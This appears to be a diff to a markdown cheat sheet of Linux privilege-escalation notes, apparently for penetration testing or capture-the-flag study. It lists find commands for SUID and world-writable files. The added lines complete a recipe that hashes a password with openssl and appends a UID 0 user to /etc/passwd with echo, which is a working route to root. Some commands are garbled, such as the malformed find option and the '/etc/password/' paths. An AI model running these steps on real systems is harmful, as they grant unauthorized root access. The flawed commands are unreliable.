@@ -15,8 +15,11 @@ Three variations of the find command for getting SUID executables:
 * `find / -perm -u=s -type f 2>/dev/null`
 # Find World Writeable Files
 * `find . -perm -o+w -exec -type f 2>/dev/null`
-# Privelege Escalation via writeable /etc/password/
+# Privelege Escalation via writeable /etc/passwd/
 * create password
   * `openssl passwd -1 -salt [user] [password]`
 * copy root from /etc/password/
-* paste output of 
+* paste output of openssl to the root password copy
+* change root to your username 
+* append this to /etc/passwd/
+  * `echo [user]:[ssloutput]:0:0:/root/root:/bin/bash >> /etc/passwd`
